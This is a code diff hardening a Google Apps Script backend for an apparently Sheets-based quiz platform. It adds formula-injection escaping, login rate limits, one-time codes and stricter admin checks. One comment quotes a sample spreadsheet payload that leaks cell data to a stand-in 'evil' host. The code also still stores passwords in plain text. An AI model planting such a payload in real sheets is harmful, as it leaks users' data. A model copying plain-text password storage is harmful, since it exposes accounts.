@@ -79,8 +79,28 @@ function handleRequest(e) {
     if (sheets.backup.getLastRow() === 0) sheets.backup.appendRow(["Email", "Code", "Date", "D", "IP", "Location"]);
 
     const type = e.parameter.type;
+    // v3.47: emails are matched case-insensitively and trimmed everywhere, so
+    // "Name@Gmail.com " and "name@gmail.com" are the same account.
+    ["email", "targetEmail", "newEmail"].forEach(k => {
+      if (e.parameter[k] !== undefined && e.parameter[k] !== null) e.parameter[k] = String(e.parameter[k]).trim().toLowerCase();
+    });
 
     // --- HELPERS ---
+    function em_(v) { return String(v || "").trim().toLowerCase(); }
+    // Formula-injection guard (v3.47): any user-supplied text starting with
+    // = + - @ would be executed by Sheets (e.g. =IMAGE("https://evil/?"&A2)
+    // leaks data when an admin opens the sheet). A leading apostrophe stores
+    // it as plain text and getValues() returns the exact original string.
+    function safe_(v) {
+      if (v === undefined || v === null) return "";
+      const t = String(v);
+      return /^[=+\-@\t\r]/.test(t) ? "'" + t : t;
+    }
+    // Always-text cells (passwords, phones): keeps leading zeros and stops
+    // all-digit passwords turning into numbers that never match at login.
+    function txt_(v) { return (v === undefined || v === null || v === "") ? "" : "'" + String(v); }
+    const EMAIL_RE_ = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+
     function sendJSON(obj) {
       return ContentService.createTextOutput(JSON.stringify(obj)).setMimeType(ContentService.MimeType.JSON);
     }
@@ -88,7 +108,7 @@ function handleRequest(e) {
     function getUserRow(email) {
       const data = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < data.length; i++) {
-        if (data[i][0] === email) return i + 1; // 1-based index
+        if (em_(data[i][0]) === email) return i + 1; // 1-based index
       }
       return -1;
     }
@@ -97,11 +117,11 @@ function handleRequest(e) {
       if (!email || !token) return false;
       const adminData = sheets.admin.getDataRange().getValues();
       for (let i = 1; i < adminData.length; i++) {
-        if (adminData[i][0] === email && adminData[i][4] === token && adminData[i][3] === "Admin") return true;
+        if (em_(adminData[i][0]) === email && adminData[i][4] === token && adminData[i][3] === "Admin") return true;
       }
       const verifyData = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < verifyData.length; i++) {
-        if (verifyData[i][0] === email && verifyData[i][4] === token && verifyData[i][9] === "Admin") return true;
+        if (em_(verifyData[i][0]) === email && verifyData[i][4] === token && verifyData[i][9] === "Admin") return true;
       }
       return false;
     }
@@ -237,18 +257,18 @@ function handleRequest(e) {
       const rows = sheets.verify.getDataRange().getValues();
       if (rows[rowIdx - 1][4] !== token) return sendJSON({ success: false, message: "Unauthorized" });
 
-      if (fullName) sheets.verify.getRange(rowIdx, 11).setValue(fullName); // Col K
-      if (phone) sheets.verify.getRange(rowIdx, 17).setValue(phone);       // Col Q
-      if (college) sheets.verify.getRange(rowIdx, 18).setValue(college);   // Col R
+      if (fullName) sheets.verify.getRange(rowIdx, 11).setValue(safe_(String(fullName).slice(0, 100))); // Col K
+      if (phone) sheets.verify.getRange(rowIdx, 17).setValue(txt_(String(phone).slice(0, 30)));         // Col Q
+      if (college) sheets.verify.getRange(rowIdx, 18).setValue(safe_(String(college).slice(0, 150)));   // Col R
       
       // Update Password if provided (Optional)
       if (newPassword && newPassword.length >= 4) {
-        sheets.verify.getRange(rowIdx, 15).setValue(newPassword); // Col O
+        sheets.verify.getRange(rowIdx, 15).setValue(txt_(newPassword)); // Col O
         // Also update in Admin sheet if exists
         const adminRows = sheets.admin.getDataRange().getValues();
         for(let i=1; i<adminRows.length; i++) {
-          if(adminRows[i][0] === email) {
-            sheets.admin.getRange(i+1, 6).setValue(newPassword);
+          if(em_(adminRows[i][0]) === email) {
+            sheets.admin.getRange(i+1, 6).setValue(txt_(newPassword));
           }
         }
       }
@@ -283,7 +303,8 @@ function handleRequest(e) {
         if (base64Data.length > 45000) {
           return sendJSON({ success: false, message: "Image too large — please choose a smaller photo." });
         }
-        const mime = mimeType || "image/jpeg";
+        const mime = /^image\/(jpeg|png|webp|gif)$/.test(mimeType || "") ? mimeType : "image/jpeg";
+        if (!/^[A-Za-z0-9+/]+={0,2}$/.test(base64Data)) return sendJSON({ success: false, message: "Invalid image data." });
         const avatarUrl = "data:" + mime + ";base64," + base64Data;
 
         sheets.verify.getRange(rowIdx, 16).setValue(avatarUrl);
@@ -296,9 +317,15 @@ function handleRequest(e) {
 
     // APPLY REFERRAL
     if (type === "applyReferral") {
-      const { email, token, code } = e.parameter;
-      const rowIdx = getUserRow(email);
-      if (rowIdx === -1) return sendJSON({ success: false, message: "User not found" });
+      const { email, token } = e.parameter;
+      const code = String(e.parameter.code || "").trim().toUpperCase();
+      if (!isValidUser(email, token)) return sendJSON({ success: false, message: "Unauthorized" });
+      if (!code) return sendJSON({ success: false, message: "Enter a referral code" });
+      // One referral per account (stops count inflation by re-applying)
+      const refLog = sheets.referrals.getDataRange().getValues();
+      for (let i = 1; i < refLog.length; i++) {
+        if (em_(refLog[i][2]) === email) return sendJSON({ success: false, message: "A referral has already been applied to this account." });
+      }
 
       // Find Referrer
       const data = sheets.verify.getDataRange().getValues();
@@ -306,14 +333,14 @@ function handleRequest(e) {
       
       for (let i = 1; i < data.length; i++) {
         // Col S (Index 18) is Referral Code
-        if (data[i][18] === code) {
+        if (String(data[i][18] || "").trim().toUpperCase() === code) {
           referrerEmail = data[i][0];
           break;
         }
       }
       
       if (!referrerEmail) return sendJSON({ success: false, message: "Invalid Referral Code" });
-      if (referrerEmail === email) return sendJSON({ success: false, message: "Cannot refer yourself" });
+      if (em_(referrerEmail) === email) return sendJSON({ success: false, message: "Cannot refer yourself" });
 
       // Log Referral
       sheets.referrals.appendRow([new Date(), referrerEmail, email, "Success"]);
@@ -321,7 +348,7 @@ function handleRequest(e) {
       // Increment Referrer's Count (Col T / Index 19)
       const refRow = getUserRow(referrerEmail);
       if (refRow > 0) {
-        const currentCount = data[refRow - 1][19] || 0;
+        const currentCount = Number(data[refRow - 1][19]) || 0;
         sheets.verify.getRange(refRow, 20).setValue(currentCount + 1);
       }
       
@@ -342,18 +369,18 @@ function handleRequest(e) {
 
       const rows = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < rows.length; i++) {
-        if (rows[i][0] === email) return sendJSON({ success: false, message: "Email already registered." });
+        if (em_(rows[i][0]) === email) return sendJSON({ success: false, message: "Email already registered." });
       }
 
       const pendingData = sheets.pending.getDataRange().getValues();
       for(let i=1; i<pendingData.length; i++) {
-        if(pendingData[i][1] === email && pendingData[i][4] !== "Approved") {
+        if(em_(pendingData[i][1]) === email && pendingData[i][4] !== "Approved") {
            return sendJSON({ success: false, message: "Request already pending approval." });
         }
       }
 
       // Log to Pending (Col F stores referral code used during registration)
-      sheets.pending.appendRow([new Date(), email, ip, location, "Pending", referralCode || ""]);
+      sheets.pending.appendRow([new Date(), email, safe_(String(ip || "").slice(0, 60)), safe_(String(location || "").slice(0, 120)), "Pending", safe_(String(referralCode || "").trim().toUpperCase().slice(0, 20))]);
       return sendJSON({ success: true, message: "Request sent to Admin. Please wait for approval email." });
     }
 
@@ -367,7 +394,7 @@ function handleRequest(e) {
       let pendingReferralCode = "";
 
       for(let i=1; i<pendingData.length; i++) {
-        if(pendingData[i][1] === targetEmail && pendingData[i][4] === "Pending") {
+        if(em_(pendingData[i][1]) === targetEmail && pendingData[i][4] === "Pending") {
           pendingRowIdx = i + 1;
           pendingReferralCode = pendingData[i][5] || "";
           break;
@@ -377,7 +404,7 @@ function handleRequest(e) {
 
       const verifyRows = sheets.verify.getDataRange().getValues();
       for(let i=1; i<verifyRows.length; i++) {
-        if(verifyRows[i][0] === targetEmail) return sendJSON({ success: false, message: "User already exists." });
+        if(em_(verifyRows[i][0]) === targetEmail) return sendJSON({ success: false, message: "User already exists." });
       }
 
       // GENERATE CREDENTIALS
@@ -390,7 +417,7 @@ function handleRequest(e) {
       // 10:Name, 11:LoginTime, 12:LastActive, 13:Duration, 14:Password, 15:Avatar, 16:Phone, 17:College, 18:RefCode, 19:RefCount
       sheets.verify.appendRow([
         targetEmail, code, "Pending", new Date(), "", 0, "", "No", "", "User", 
-        targetEmail.split('@')[0], "", "", "", password, 
+        targetEmail.split('@')[0], "", "", "", txt_(password), 
         "", "", "", refCode, 0
       ]);
 
@@ -401,7 +428,7 @@ function handleRequest(e) {
       if (pendingReferralCode) {
         const allUsers = sheets.verify.getDataRange().getValues();
         for (let i = 1; i < allUsers.length; i++) {
-          if (allUsers[i][18] === pendingReferralCode && allUsers[i][0] !== targetEmail) {
+          if (String(allUsers[i][18] || "").trim().toUpperCase() === String(pendingReferralCode).trim().toUpperCase() && em_(allUsers[i][0]) !== targetEmail) {
             sheets.referrals.appendRow([new Date(), allUsers[i][0], targetEmail, "Success"]);
             const refRow = getUserRow(allUsers[i][0]);
             if (refRow > 0) {
@@ -465,7 +492,7 @@ function handleRequest(e) {
       let foundRow = -1, isBlocked = false;
 
       for (let i = 1; i < rows.length; i++) {
-        if (rows[i][0] === email) {
+        if (em_(rows[i][0]) === email) {
           foundRow = i + 1;
           if (rows[i][6] === "Blocked") isBlocked = true;
           break;
@@ -476,11 +503,11 @@ function handleRequest(e) {
         // Distinguish pending-approval from never-registered
         const pendingData = sheets.pending.getDataRange().getValues();
         for (let i = 1; i < pendingData.length; i++) {
-          if (pendingData[i][1] === email && pendingData[i][4] === "Pending") {
+          if (em_(pendingData[i][1]) === email && pendingData[i][4] === "Pending") {
             return sendJSON({ success: false, message: "⏳ Account pending admin approval. Please wait for the approval email." });
           }
         }
-        sheets.deny.appendRow([new Date(), ip || "", location || "", "Not Registered: " + email]);
+        sheets.deny.appendRow([new Date(), safe_(ip), safe_(location), "Not Registered: " + email]);
         return sendJSON({ success: false, message: "🚫 Email not found. Please register first." });
       }
 
@@ -499,7 +526,7 @@ function handleRequest(e) {
       sheets.verify.getRange(foundRow, 5).setValue("");
       sheets.verify.getRange(foundRow, 8).setValue("No");
 
-      if (sheets.backup) sheets.backup.appendRow([email, code, new Date(), "", ip, location]);
+      if (sheets.backup) sheets.backup.appendRow([email, code, new Date(), "", safe_(ip), safe_(location)]);
 
       try {
         // v3.35 branded code mail: code in the subject (visible on the
@@ -524,20 +551,32 @@ function handleRequest(e) {
     if (type === "verifyCode") {
       const method = e.parameter.method || 'code'; 
       const email = e.parameter.email;
-      const secret = e.parameter.code;
+      const rawSecret = String(e.parameter.code === undefined || e.parameter.code === null ? "" : e.parameter.code);
+      const secret = method === 'password' ? rawSecret : rawSecret.trim();
       const ip = e.parameter.ip || "";
       const location = e.parameter.location || "";
+      if (!email || !secret) return sendJSON({ success: false, message: method === 'password' ? "Enter your email and password." : "Enter the code from your email." });
+      // Brute-force guard (v3.47): 5 wrong tries → 15-minute lock; a code
+      // that has been guessed at 5 times is also burned.
+      const cache = CacheService.getScriptCache();
+      const failKey = "vfail_" + email;
+      const fails = Number(cache.get(failKey)) || 0;
+      if (fails >= 5) return sendJSON({ success: false, message: "Too many failed attempts. Please wait 15 minutes, then request a new code." });
+      const noteFail_ = (rowIdx) => {
+        cache.put(failKey, String(fails + 1), 900);
+        if (fails + 1 >= 5 && method !== 'password' && rowIdx > 0) sheets.verify.getRange(rowIdx, 2).setValue("");
+      };
 
       let isValid = false;
       let role = "User";
-      let fullName = email.split('@')[0];
+      let fullName = String(email || "").split('@')[0];
       let avatar = "";
       let foundRowIdx = -1;
 
       const rows = sheets.verify.getDataRange().getValues();
 
       for (let i = 1; i < rows.length; i++) {
-        if (rows[i][0] === email) {
+        if (em_(rows[i][0]) === email) {
           foundRowIdx = i + 1;
           if (rows[i][6] === "Blocked") return sendJSON({ success: false, message: "🚫 Account is blocked." });
           role = rows[i][9] || "User";
@@ -553,18 +592,23 @@ function handleRequest(e) {
         let adminPass = "";
         const adminData = sheets.admin.getDataRange().getValues();
         for (let j = 1; j < adminData.length; j++) {
-          if (adminData[j][0] === email) adminPass = adminData[j][5];
+          if (em_(adminData[j][0]) === email) adminPass = String(adminData[j][5] === undefined || adminData[j][5] === null ? "" : adminData[j][5]);
         }
-        const userPass = rows[foundRowIdx - 1][14]; // Col O
+        const rawUserPass = rows[foundRowIdx - 1][14]; // Col O
+        const userPass = String(rawUserPass === undefined || rawUserPass === null ? "" : rawUserPass);
 
-        if (secret === adminPass || secret === userPass) {
+        // Empty stored passwords never match (previously "" === "" let anyone in).
+        if ((adminPass !== "" && secret === adminPass) || (userPass !== "" && secret === userPass)) {
           isValid = true;
         } else {
+          noteFail_(foundRowIdx);
           return sendJSON({ success: false, message: "Invalid email or password." });
         }
       } else {
-        if (rows[foundRowIdx - 1][1].toString() !== secret.toString()) {
-          return sendJSON({ success: false, message: "Invalid Code" });
+        const stored = String(rows[foundRowIdx - 1][1] === undefined || rows[foundRowIdx - 1][1] === null ? "" : rows[foundRowIdx - 1][1]).trim();
+        if (!stored || stored !== secret) {
+          noteFail_(foundRowIdx);
+          return sendJSON({ success: false, message: stored ? "Invalid Code" : "No active code — please request a new one." });
         }
         isValid = true;
       }
@@ -573,6 +617,8 @@ function handleRequest(e) {
         const token = Utilities.getUuid();
         const now = new Date();
 
+        cache.remove(failKey);
+        if (method !== 'password') sheets.verify.getRange(foundRowIdx, 2).setValue(""); // one-time code
         sheets.verify.getRange(foundRowIdx, 3).setValue("Verified");
         sheets.verify.getRange(foundRowIdx, 4).setValue(now);
         sheets.verify.getRange(foundRowIdx, 5).setValue(token);
@@ -585,7 +631,7 @@ function handleRequest(e) {
         // Sync Admin Token
         const adminData = sheets.admin.getDataRange().getValues();
         for (let k = 1; k < adminData.length; k++) {
-          if (adminData[k][0] === email) sheets.admin.getRange(k + 1, 5).setValue(token);
+          if (em_(adminData[k][0]) === email) sheets.admin.getRange(k + 1, 5).setValue(token);
         }
 
         logActivity(sheets.activity, email, "Login", token, ip, location);
@@ -689,8 +735,9 @@ function handleRequest(e) {
     }
 
     if (type === "saveScore") {
-      const { email, subject, college, score, total, percentage } = e.parameter;
-      sheets.history.appendRow([new Date(), email, subject, college, score, total, percentage]);
+      const { email, token, subject, college, score, total, percentage } = e.parameter;
+      if (!isValidUser(email, token)) return sendJSON({ success: false, message: "Unauthorized" });
+      sheets.history.appendRow([new Date(), email, safe_(String(subject || "General").slice(0, 120)), safe_(String(college || "").slice(0, 120)), Number(score) || 0, Number(total) || 0, Number(percentage) || 0]);
       return sendJSON({ success: true, message: "Score saved" });
     }
 
@@ -705,7 +752,7 @@ function handleRequest(e) {
       const data = sheets.history.getDataRange().getValues();
       const history = [];
       for (let i = 1; i < data.length; i++) {
-        if (data[i][1] === email) {
+        if (em_(data[i][1]) === email) {
           history.push({
             date: data[i][0] ? new Date(data[i][0]).toLocaleString() : "",
             subject: data[i][2] || "",
@@ -742,7 +789,7 @@ function handleRequest(e) {
       if (!isAdmin(email, token)) return sendJSON({ success: false, message: "Unauthorized" });
       const rows = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < rows.length; i++) {
-        if (rows[i][0] === targetEmail) {
+        if (em_(rows[i][0]) === targetEmail) {
           const newVal = (rows[i][6] === "Blocked") ? "" : "Blocked";
           sheets.verify.getRange(i + 1, 7).setValue(newVal);
           return sendJSON({ success: true, blocked: newVal });
@@ -756,7 +803,7 @@ function handleRequest(e) {
       if (!isAdmin(email, token)) return sendJSON({ success: false, message: "Unauthorized" });
       const rows = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < rows.length; i++) {
-        if (rows[i][0] === targetEmail) {
+        if (em_(rows[i][0]) === targetEmail) {
           sheets.verify.getRange(i + 1, 5).setValue("");
           sheets.verify.getRange(i + 1, 8).setValue("No");
           return sendJSON({ success: true, message: "User logged out" });
@@ -776,7 +823,7 @@ function handleRequest(e) {
       let width = 0;
       for (const k in vals) if (info.cols[k] !== undefined) width = Math.max(width, info.cols[k] + 1);
       const row = new Array(width).fill("");
-      for (const k in vals) if (info.cols[k] !== undefined) row[info.cols[k]] = vals[k];
+      for (const k in vals) if (info.cols[k] !== undefined) row[info.cols[k]] = safe_(vals[k]);
       sheets.mcq.appendRow(row);
       return sendJSON({ success: true, message: "MCQ Added" });
     }
@@ -795,12 +842,33 @@ function handleRequest(e) {
     }
 
     if (type === "addAdminUser") {
-      const { email, token, newEmail, fullName, role, password } = e.parameter;
-      if (!isSuperAdmin(email)) return sendJSON({ success: false, message: "Super Admin only." });
-      sheets.admin.appendRow([newEmail, fullName, "Active", role, "", password, new Date()]);
-      // Add to verify sheet with consistent columns
-      sheets.verify.appendRow([newEmail, "", "Active", "", "", "", 0, "No", "", role, fullName, "", "", "", password, "", "", "", generateReferralCode(newEmail), 0]);
-      return sendJSON({ success: true, message: "Admin Added" });
+      const { email, token, newEmail, password } = e.parameter;
+      // v3.47: the super-admin email alone is NOT proof of identity — the
+      // caller must also hold that account's live session token.
+      if (!isSuperAdmin(email) || !isAdmin(email, token)) return sendJSON({ success: false, message: "Super Admin only." });
+      if (!newEmail || !EMAIL_RE_.test(newEmail)) return sendJSON({ success: false, message: "Enter a valid email address." });
+      const role = e.parameter.role === "User" ? "User" : "Admin";
+      const fullName = String(e.parameter.fullName || newEmail.split('@')[0]).slice(0, 100);
+      if (!password || String(password).length < 6) return sendJSON({ success: false, message: "Password must be at least 6 characters." });
+      // Admin sheet: update the existing row or append one
+      const adminRows = sheets.admin.getDataRange().getValues();
+      let adminRow = -1;
+      for (let i = 1; i < adminRows.length; i++) if (em_(adminRows[i][0]) === newEmail) { adminRow = i + 1; break; }
+      if (adminRow > 0) {
+        sheets.admin.getRange(adminRow, 2, 1, 5).setValues([[safe_(fullName), "Active", role, adminRows[adminRow - 1][4], txt_(password)]]);
+      } else {
+        sheets.admin.appendRow([newEmail, safe_(fullName), "Active", role, "", txt_(password), new Date()]);
+      }
+      // Verify sheet: update role/name/password, or append with the standard
+      // 20 columns (5:Count=0, 6:Blocked="").
+      const vRow = getUserRow(newEmail);
+      if (vRow > 0) {
+        sheets.verify.getRange(vRow, 10, 1, 2).setValues([[role, safe_(fullName)]]);
+        sheets.verify.getRange(vRow, 15).setValue(txt_(password));
+      } else {
+        sheets.verify.appendRow([newEmail, "", "Active", "", "", 0, "", "No", "", role, safe_(fullName), "", "", "", txt_(password), "", "", "", generateReferralCode(newEmail), 0]);
+      }
+      return sendJSON({ success: true, message: (adminRow > 0 || vRow > 0 ? "Account updated: " : "Account created: ") + newEmail + " (" + role + ")" });
     }
 
     // =========================================
@@ -873,7 +941,7 @@ function handleRequest(e) {
         } catch (e) { match = false; }
         if (!match) return sendJSON({ success: false, message: "Stored data does not match the original file — the upload was corrupted. Please retry the upload." });
       }
-      sheets.pdfLib.appendRow([id, name, category || "Notes", desc || "", Number(sizeBytes) || 0, nParts, Number(partChars) || 500000, email, new Date(), true, expected]);
+      sheets.pdfLib.appendRow([safe_(id), safe_(name), safe_(category || "Notes"), safe_(desc || ""), Number(sizeBytes) || 0, nParts, Number(partChars) || 500000, email, new Date(), true, expected]);
       return sendJSON({ success: true, message: "PDF published to the Study Materials panel" });
     }
 
@@ -962,14 +1030,17 @@ function handleRequest(e) {
     return sendJSON({ success: false, message: "Invalid Request" });
 
   } catch (err) {
-    return sendJSON({ success: false, error: err.toString() });
+    // sendJSON is declared inside try{} and may not exist yet if the failure
+    // happened early (e.g. openById) — build the reply directly.
+    return ContentService.createTextOutput(JSON.stringify({ success: false, message: "Server error", error: err.toString() })).setMimeType(ContentService.MimeType.JSON);
   } finally {
     lock.releaseLock();
   }
 }
 
 function logActivity(sheet, email, action, token, ip, location) {
-  if (sheet) sheet.appendRow([new Date(), email, action, ip || "", location || "", token || ""]);
+  const safe = (v) => { const t = String(v || ""); return /^[=+\-@]/.test(t) ? "'" + t : t; };
+  if (sheet) sheet.appendRow([new Date(), email, action, safe(ip), safe(location), token || ""]);
 }
 
 /* =========================================
